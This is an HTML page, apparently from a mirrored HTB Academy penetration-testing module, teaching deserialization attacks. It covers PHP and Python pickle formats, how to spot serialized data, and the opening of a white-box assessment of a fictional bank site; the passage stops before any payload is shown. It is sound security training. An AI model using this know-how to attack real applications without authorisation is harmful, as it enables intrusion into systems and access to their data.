@@ -1,0 +1,1576 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Introduction to Deserialization Attacks · HTB Academy Library</title>
+<meta name="description" content="Serialization is the process of taking an object from memory and converting it into a series of bytes so that it can be stored or transmitted over a network and then reconstructed later on, perhaps by a different…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Introduction to Deserialization Attacks</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Introduction to Deserialization Attacks</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=senior-web-penetration-tester">Senior Web Penetration Tester</a><a class="badge cat-offensive" href="../../modules/?category=offensive">Offensive</a></div>
+    <h1>Introduction to Deserialization Attacks</h1>
+    <p class="module-summary">Serialization is the process of taking an object from memory and converting it into a series of bytes so that it can be stored or transmitted over a network and then reconstructed later on, perhaps by a different…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>15 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±49 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>23 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>10.847 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="introduction-to-deserialization-attacks" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/introduction-to-deserialization-attacks.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Introduction to Serialization<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-1-h2-1" class="anchored">Introduction</h2>
+<p><code>Serialization</code> is the process of taking an object from memory and converting it into a series of bytes so that it can be stored or transmitted over a network and then reconstructed later on, perhaps by a different program or in a different machine environment.</p>
+<p><code>Deserialization</code> is the reverse action: taking serialized data and reconstructing the original object in memory.</p>
+<p>Many <a href="https://www.techtarget.com/searchapparchitecture/definition/object-oriented-programming-OOP" target="_blank" rel="noopener noreferrer">object-oriented</a> programming languages support serialization natively, including, but not limited to:</p>
+<ul>
+<li>Java</li>
+<li>Ruby</li>
+<li>Python</li>
+<li>PHP</li>
+<li>C#</li>
+</ul>
+<p>For the duration of this module, we will only focus on <code>Python</code> and <code>PHP</code>; however, please note that the same concepts taught may be reapplied to most, if not all, languages that support serialization.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">PHP Serialization</h2>
+<p>As an example, this is how we would <code>serialize an array in PHP</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php -a
+
+Interactive shell
+
+php &gt; $original_data = array("HTB", 123, 7.77);
+php &gt; $serialized_data = serialize($original_data);
+php &gt; echo $serialized_data;
+a:3:{i:0;s:3:"HTB";i:1;i:123;i:2;d:7.77;}
+php &gt; $reconstructed_data = unserialize($serialized_data);
+php &gt; var_dump($reconstructed_data);
+array(3) {
+  [0]=&gt;
+  string(3) "HTB"
+  [1]=&gt;
+  int(123)
+  [2]=&gt;
+  float(7.77)
+}
+</code></pre></div><p>As you can see, <code>$original_data</code> is an array containing one <code>string</code> (<code>"HTB"</code>), one <code>integer</code> (<code>123</code>), and one <code>double</code> (<code>7.77</code>). Using the <code>serialize</code> function, the array is turned into bytes that represent the array. We carry on to <code>unserialize</code> this serialized string and restore the original array as verified by the <code>var_dump</code> of <code>$reconstructed_data</code>.</p>
+<p>Serialized objects in PHP are easy to read, unlike serialized objects in many other languages, which may look like complete gibberish to the human eye, as you will see in the Python example, but before that, let's understand what the letters and numbers in the serialized data mean:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">a:<span class="hljs-number">3</span>:{ <span class="hljs-comment">// (A)rray with (3) items</span>
+    i:<span class="hljs-number">0</span>;s:<span class="hljs-number">3</span>: <span class="hljs-string">"HTB"</span>; <span class="hljs-comment">// (I)ndex (0); (S)tring with length (3) and value: "HTB"</span>
+    i:<span class="hljs-number">1</span>;i:<span class="hljs-number">123</span>; <span class="hljs-comment">// (I)ndex (1); (I)nteger with value (123)</span>
+    i:<span class="hljs-number">2</span>;d:<span class="hljs-number">7.77</span>; <span class="hljs-comment">// (I)ndex (2); (D)ouble with value (7.77)</span>
+}
+</code></pre></div><hr>
+<h2 id="section-1-h2-3" class="anchored">Python Serialization</h2>
+<p>Similar to the PHP example above, we will <code>serialize an array in Python</code>. There are multiple libraries for Python which implement serialization, such as <a href="https://pyyaml.org/" target="_blank" rel="noopener noreferrer">PyYAML</a> and <a href="https://jsonpickle.github.io/" target="_blank" rel="noopener noreferrer">JSONpickle</a>. However, <a href="https://docs.python.org/3/library/pickle.html" target="_blank" rel="noopener noreferrer">Pickle</a> is the native implementation, and it is what will be used in this example.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3
+
+Python 3.10.7 (main, Sep  8 2022, 14:34:29) [GCC 12.2.0] on linux
+Type "help", "copyright", "credits" or "license" for more information.
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; import pickle</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; original_data = [<span class="hljs-string">"HTB"</span>, 123, 7.77]</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; serialized_data = pickle.dumps(original_data)</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; <span class="hljs-built_in">print</span>(serialized_data)</span>
+b'\x80\x04\x95\x16\x00\x00\x00\x00\x00\x00\x00]\x94(\x8c\x03HTB\x94K{G@\x1f\x14z\xe1G\xae\x14e.'
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; reconstructed_data = pickle.loads(serialized_data)</span>
+<span class="hljs-meta prompt_">&gt;</span><span class="language-bash">&gt;&gt; <span class="hljs-built_in">print</span>(reconstructed_data)</span>
+['HTB', 123, 7.77]
+</code></pre></div><p>Reading the serialized data <code>pickle</code> outputs is much harder than reading the output PHP provides. However, it is still possible. According to <a href="https://github.com/python/cpython/blob/main/Lib/pickletools.py#L38" target="_blank" rel="noopener noreferrer">comments</a> in the <code>pickle</code> library, a <code>pickle</code> is a <code>program</code> for a <code>virtual pickle machine</code> (PM). The <code>PM</code> contains a <code>stack</code> and a <code>memo</code> (long-term memory), and a <code>pickled</code> object is just a sequence of <code>opcodes</code> for the <code>PM</code> to execute, which will recreate an arbitrary object on the <code>stack</code>.</p>
+<p>The PM's <code>stack</code> is a <a href="https://www.geeksforgeeks.org/lifo-last-in-first-out-approach-in-programming/" target="_blank" rel="noopener noreferrer">Last-In-First-Out (LIFO)</a> data structure. You may <code>push</code> items onto the <code>top</code> of the stack, and you may <code>pop</code> the <code>top</code> object <code>off</code> of the stack.</p>
+<p>Quoting from <a href="https://github.com/python/cpython/blob/3.10/Lib/pickle.py#L469" target="_blank" rel="noopener noreferrer">comments</a> in the <code>pickle</code> library, the PM's <code>memo</code> is a "data structure which remembers which objects the pickler has already seen, so that shared or recursive objects are pickled by reference and not by value."</p>
+<p>In <a href="https://github.com/python/cpython/blob/3.10/Lib/pickle.py#L111" target="_blank" rel="noopener noreferrer">Lib/pickle.py</a> (Python 3.10), we can see all of the <code>pickle opcodes</code> defined, and by referring to them, as well as the source code for the various pickling functions, we can piece together what our <code>serialized_data</code> does exactly when it is passed to <code>pickle.loads()</code>:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-string">'\x80\x04'</span>
+<span class="hljs-comment"># PROTO 4</span>
+<span class="hljs-comment"># Tell the PM that we are using protocol version 4. This is the default since Python 3.8.</span>
+<span class="hljs-comment"># Protocol versions 3-5 can not be unpickled by Python 2.x.</span>
+
+<span class="hljs-string">'\x95\x16\x00\x00\x00\x00\x00\x00\x00'</span> 
+<span class="hljs-comment"># FRAME 16</span>
+<span class="hljs-comment"># Essentially we are telling the PM that the serialized data is 16 bytes long.</span>
+<span class="hljs-comment"># The argument is calculated like this: </span>
+<span class="hljs-comment"># `struct.pack("&lt;Q", len(b']\x94(\x8c\x03HTB\x94K{G@\x1f\x14z\xe1G\xae\x14e.')) = b'\x16\x00\x00\x00\x00\x00\x00\x00'`.</span>
+
+<span class="hljs-string">']'</span> 
+<span class="hljs-comment"># EMPTY_LIST</span>
+<span class="hljs-comment"># Pushes an empty list onto the stack. </span>
+<span class="hljs-comment"># Eventually, we will append the items to this list after we have defined them.</span>
+
+<span class="hljs-string">'\x94'</span> 
+<span class="hljs-comment"># MEMOIZE</span>
+<span class="hljs-comment"># This stores the object on the top of the stack in the 'memo' which is akin to long-term memory. </span>
+<span class="hljs-comment"># The memo is used to keep transient objects alive during pickling. </span>
+<span class="hljs-comment"># In this case we are 'memozing' the empty list we just pushed onto the stack. </span>
+<span class="hljs-comment"># This opcode is called when pickling any of the following types:</span>
+<span class="hljs-comment"># - __reduce__</span>
+<span class="hljs-comment"># - bytes</span>
+<span class="hljs-comment"># - bytearray</span>
+<span class="hljs-comment"># - string</span>
+<span class="hljs-comment"># - tuple</span>
+<span class="hljs-comment"># - list</span>
+<span class="hljs-comment"># - dict</span>
+<span class="hljs-comment"># - set </span>
+<span class="hljs-comment"># - frozenset</span>
+<span class="hljs-comment"># - global</span>
+
+<span class="hljs-string">'('</span> 
+<span class="hljs-comment"># MARK</span>
+<span class="hljs-comment"># Pushes the special 'markobject' on the stack.</span>
+<span class="hljs-comment"># This will be referred to later as the starting point for our array items.</span>
+
+<span class="hljs-string">'\x8c\x03HTB'</span> 
+<span class="hljs-comment"># SHORT_BINUNICODE 3 HTB</span>
+<span class="hljs-comment"># Pushes the unicode string with length 3 'HTB' onto the stack.</span>
+
+<span class="hljs-string">'\x94'</span> 
+<span class="hljs-comment"># MEMOIZE</span>
+<span class="hljs-comment"># We tell the PM to 'memoize' the string that we just pushed onto the stack.</span>
+
+<span class="hljs-string">'K{'</span> 
+<span class="hljs-comment"># BININT1 {</span>
+<span class="hljs-comment"># Pushes a 1-byte unsigned int with value 123 onto the stack. </span>
+<span class="hljs-comment"># '{' is the byte representation of 123 calculated as so: </span>
+<span class="hljs-comment"># `chr(123) = b'{'`</span>
+
+<span class="hljs-string">'G@\x1f\x14z\xe1G\xae\x14'</span> 
+<span class="hljs-comment"># BINFLOAT @\x1f\x14z\xe1G\xae\x14</span>
+<span class="hljs-comment"># Pushes a float with the value 7.77 onto the stack. </span>
+<span class="hljs-comment"># '@\x1f\x14z\xe1G\xae\x14' is the 8-byte float encoding of 7.77 which is calculated like this: </span>
+<span class="hljs-comment"># `struct.pack("&gt;d", 7.77) = b'@\x1f\x14z\xe1G\xae\x14'`</span>
+
+<span class="hljs-string">'e'</span>
+<span class="hljs-comment"># APPENDS</span>
+<span class="hljs-comment"># We are telling the PM to extend the empty list on the stack with all items we just defined back up until the 'markobject' we defined earlier.</span>
+
+<span class="hljs-string">'.'</span> 
+<span class="hljs-comment"># STOP</span>
+<span class="hljs-comment"># This is how we tell the PM we are at the end of the pickle. </span>
+<span class="hljs-comment"># The original array `['HTB', 123, 7.77]` was recreated and now sits at the top of the stack.</span>
+</code></pre></div></div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Introduction to Deserialization Attacks<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-2-h2-1" class="anchored">Introduction</h2>
+<p>As was stated in the previous section, <code>deserialization</code> is the reverse action to <code>serialization</code>, specifically taking in serialized data and reconstructing the original object in memory.</p>
+<p>If an application ever deserializes <code>user-controlled</code> data, then there is a possibility for a <code>deserialization attack</code> to occur. An attack would involve taking serialized data generated by the application and modifying it for our benefit or perhaps generating and supplying our own serialized data.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">History</h2>
+<p>Deserialization has been known as an attack vector since 2011, but it only went viral in 2016 with the <code>Java Deserialization Apocalypse</code>. This was the result of a <a href="https://frohoff.github.io/appseccali-marshalling-pickles/" target="_blank" rel="noopener noreferrer">talk</a> delivered in 2015, in which security researchers <a href="https://twitter.com/frohoff" target="_blank" rel="noopener noreferrer">@frohoff</a> and <a href="https://twitter.com/gebl" target="_blank" rel="noopener noreferrer">@gebl</a> explained deserialization attacks in great detail and released the infamous tool for generating Java deserialization payloads named <a href="https://github.com/frohoff/ysoserial" target="_blank" rel="noopener noreferrer">ysoserial</a>.</p>
+<p>Nowadays, insecure deserialization features in the <a href="https://owasp.org/Top10/" target="_blank" rel="noopener noreferrer">OWASP Top 10</a> under the <code>A08:2021-Software and Data Integrity Failures</code> category and <a href="https://cve.mitre.org/cgi-bin/cvekey.cgi?keyword=deserialization" target="_blank" rel="noopener noreferrer">many CVEs</a> are published each year regarding this topic.</p>
+<hr>
+<h2 id="section-2-h2-3" class="anchored">Attacks</h2>
+<p>Throughout this module, we will cover two primary <code>deserialization attacks</code>:</p>
+<ul>
+<li>Object Injection</li>
+<li>Remote Code Execution</li>
+</ul>
+<p><code>Object Injection</code> means modifying the serialized data so that the server will receive unintended information upon deserialization. For example, imagine a serialized object containing a user's role on the website. If we had control of this object, we could modify it so that when the server deserializes the object, it will instead say we have an administrative role.</p>
+<p><code>Remote Code Execution</code> is self-explanatory: in this attack, we supply a serialized payload which results in command execution upon being deserialized on the server side.</p>
+<hr>
+<h2 id="section-2-h2-4" class="anchored">Identifying Serialization</h2>
+<h4>White-Box</h4>
+<p>When we have access to the source code, we want to look for specific function calls to identify possible deserialization vulnerabilities quickly. These functions include (but are certainly not limited to):</p>
+<ul>
+<li><code>unserialize()</code> - PHP</li>
+<li><code>pickle.loads()</code> - Python Pickle</li>
+<li><code>jsonpickle.decode()</code> - Python JSONPickle</li>
+<li><code>yaml.load()</code> - Python PyYAML / ruamel.yaml</li>
+<li><code>readObject()</code> - Java</li>
+<li><code>Deserialize()</code> - C# / .NET</li>
+<li><code>Marshal.load()</code> - Ruby</li>
+</ul>
+<h4>Black-Box</h4>
+<p>If we do not have access to the source code, it is still easy to identify serialized data due to the distinct characteristics in serialized data:</p>
+<ul>
+<li>If it looks like: <code>a:4:{i:0;s:4:"Test";i:1;s:4:"Data";i:2;a:1:{i:0;i:4;}i:3;s:7:"ACADEMY";}</code> - PHP</li>
+<li>If it looks like: <code>(lp0\nS'Test'\np1\naS'Data'\np2\na(lp3\nI4\naaS'ACADEMY'\np4\na.</code> - Pickle Protocol 0, <a href="https://github.com/python/cpython/blob/2.7/Lib/pickle.py#L177" target="_blank" rel="noopener noreferrer">default for Python 2.x</a></li>
+<li>Bytes starting with <code>80 01</code> (Hex) and ending with <code>.</code> - Pickle Protocol 1, Python 2.x</li>
+<li>Bytes starting with <code>80 02</code> (Hex) and ending with <code>.</code> - Pickle Protocol 2, Python 2.3+</li>
+<li>Bytes starting with <code>80 03</code> (Hex) and ending with <code>.</code> - Pickle Protocol 3, <a href="https://github.com/python/cpython/blob/3.7/Lib/pickle.py#L379" target="_blank" rel="noopener noreferrer">default for Python 3.0-3.7</a></li>
+<li>Bytes starting with <code>80 04 95</code> (Hex) and ending with <code>.</code> - Pickle Protocol 4, <a href="https://github.com/python/cpython/blob/3.8/Lib/pickle.py#L415" target="_blank" rel="noopener noreferrer">default for Python 3.8+</a></li>
+<li>Bytes starting with <code>80 05 95</code> (Hex) and ending with <code>.</code> - Pickle Protocol 5, Python 3.x</li>
+<li><code>["Test", "Data", [4], "ACADEMY"]</code> - JSONPickle, Python 2.7 / 3.6+</li>
+<li><code>- Test\n- Data\n- - 4\n- ACADEMY\n</code> - PyYAML / ruamel.yaml, Python 3.6+</li>
+<li>Bytes starting with <code>AC ED 00 05 73 72</code> (Hex) or <code>rO0ABXNy</code> (Base64) - <a href="https://maxchadwick.xyz/blog/java-serialized-object-detection" target="_blank" rel="noopener noreferrer">Java</a></li>
+<li>Bytes starting with <code>00 01 00 00 00 ff ff ff ff</code> (Hex) or <code>AAEAAAD/////</code> (Base64) - C# / .NET</li>
+<li>Bytes starting with <code>04 08</code> (Hex) - Ruby</li>
+</ul>
+<p>Some tools have been developed to detect serialized data automatically. For example <a href="https://portswigger.net/bappstore/ae1cce0c6d6c47528b4af35faebc3ab3" target="_blank" rel="noopener noreferrer">Freddy</a> is an extension for <a href="https://portswigger.net/burp" target="_blank" rel="noopener noreferrer">BurpSuite</a> which aids with the detection and exploitation of <code>Java/.NET</code> serialization.</p>
+<hr>
+<h2 id="section-2-h2-5" class="anchored">Onwards</h2>
+<p>Now that we've covered serialization and deserialization attacks at a high level let's dive deep into exploiting both PHP and Python deserialization vulnerabilities.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Identifying a Vulnerability (PHP)<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-3-h2-1" class="anchored">Scenario (HTBank)</h2>
+<p>Let's imagine that <code>HTBank GmbH</code> asked us to perform a white-box assessment of their newly developed website. They provided us with a URL, the website's source code, and the hint that it is impossible to create accounts with <code>@htbank.com</code> email addresses because these are what administrators use.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Exploring the Site</h2>
+<p>Browsing to the website, we are greeted with a login screen for which we were given no credentials.</p>
+<p><img class="md-image" src="../../assets/media/86/8648a87d26252a8d.webp" alt="HTBank login page with fields for email and password, 'Remember Me' checkbox, and 'Log in' button. Links for login, register, hotline, and support email. Footer © 2022 HTBank GmbH." width="1242" height="437" loading="lazy" decoding="async" data-full="../../assets/media/86/8648a87d26252a8d.webp" data-caption="HTBank login page with fields for email and password, 'Remember Me' checkbox, and 'Log in' button. Links for login, register, hotline, and support email. Footer © 2022 HTBank GmbH."></p>
+<p>We do notice that there is an option to register a new account. We can verify that attempting to register a user with an <code>@htbank.com</code> email address results in a <code>The email format is invalid</code> error message, so we will register a test account with the credentials <code>pentest@test.com:pentest</code> and subsequently log in.</p>
+<p><img class="md-image" src="../../assets/media/f4/f4798647592f5c8f.webp" alt="HTBank registration page with fields for username 'pentest', email 'pentest@test.com', and password. 'Register' button. Links for login, register, hotline, and support email. Footer © 2022 HTBank GmbH." width="1242" height="503" loading="lazy" decoding="async" data-full="../../assets/media/f4/f4798647592f5c8f.webp" data-caption="HTBank registration page with fields for username 'pentest', email 'pentest@test.com', and password. 'Register' button. Links for login, register, hotline, and support email. Footer © 2022 HTBank GmbH."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: The fact that <code>pentest</code> is allowed as a password signifies the lack of a password policy, but this is out of this module's scope.</p>
+    </div>
+</div>
+<p>Once logged in, we are redirected to the home page, which looks to be populated with placeholder text. Perhaps it is still under development. However, we can see a link in the navbar to <code>/settings</code>, which we should take a look at.</p>
+<p><img class="md-image" src="../../assets/media/96/9636b89a2a22d0df.webp" alt="HTBank page logged in as 'pentest'. Options for settings and logout. Contact details include hotline and support email. Page contains placeholder text (Lorem ipsum)." width="1324" height="662" loading="lazy" decoding="async" data-full="../../assets/media/96/9636b89a2a22d0df.webp" data-caption="HTBank page logged in as 'pentest'. Options for settings and logout. Contact details include hotline and support email. Page contains placeholder text (Lorem ipsum)."></p>
+<p>On the <code>Settings</code> page, we see that we can update our username, email, password, and profile picture, as well as import and export some settings. First, we can try to update our email to <code>@htbank.com</code>, but this fails again. We will ignore the profile picture upload for now and focus on the <code>Import/Export Settings</code> feature.</p>
+<p><img class="md-image" src="../../assets/media/a1/a10c450b12edf91e.webp" alt="HTBank settings page logged in as 'pentest'. Update settings form with fields for username, email, password, and profile picture upload. Buttons for 'Update', 'Import Settings', and 'Export Settings'. Contact details include hotline and support email." width="1324" height="748" loading="lazy" decoding="async" data-full="../../assets/media/a1/a10c450b12edf91e.webp" data-caption="HTBank settings page logged in as 'pentest'. Update settings form with fields for username, email, password, and profile picture upload. Buttons for 'Update', 'Import Settings', and 'Export Settings'. Contact details include hotline and support email."></p>
+<p>Clicking on <code>Export Settings</code> gives us a long string that looks to be Base64-encoded.</p>
+<p><img class="md-image" src="../../assets/media/19/1900af85d7cae43f.webp" alt="Import/Export Settings panel showing exported user settings code. Buttons for 'Import Settings' and 'Export Settings'." width="1242" height="287" loading="lazy" decoding="async" data-full="../../assets/media/19/1900af85d7cae43f.webp" data-caption="Import/Export Settings panel showing exported user settings code. Buttons for 'Import Settings' and 'Export Settings'."></p>
+<p>Since it is not clear what this string is, we will decode it locally and find out it is a serialized PHP object.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n TzoyNDoiQXBwXEhlbHBlcnNcVXNl...SNIP... | base64 -d
+
+O:24:"App\Helpers\UserSettings":4:{s:30:"App\Helpers\UserSettingsName";s:7:"pentest";s:31:"App\Helpers\UserSettingsEmail";s:16:"pentest@test.com";s:34:"App\Helpers\UserSettingsPassword";s:60:"$2y$10$kPfp572LjEN1HDYrBOoWqezWZcee58HteiIStVvRu6ndWimUqBN7a";s:36:"App\Helpers\UserSettingsProfilePic";s:11:"default.jpg";}
+</code></pre></div><p>Since this is a white-box test, we should check the source code to see exactly what this function does. Based on the file structure, we can tell that this is a <a href="https://laravel.com/" target="_blank" rel="noopener noreferrer">Laravel</a> application. To save us the effort of looking through each file, we can <code>grep</code> for the message we get after exporting our settings:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep 'Exported user settings!' -nr .
+
+./app/Http/Controllers/HTController.php:123: Session::flash('ie-message', 'Exported user settings!');
+</code></pre></div><p>Inside <code>app/Http/Controllers/HTController.php</code>, we see the following code, which handles the importing and exporting of user details.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">public</span> <span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">handleSettingsIE</span>(<span class="hljs-params">Request <span class="hljs-variable">$request</span></span>) </span>{
+    <span class="hljs-keyword">if</span> (<span class="hljs-title class_">Auth</span>::<span class="hljs-title function_ invoke__">check</span>()) {
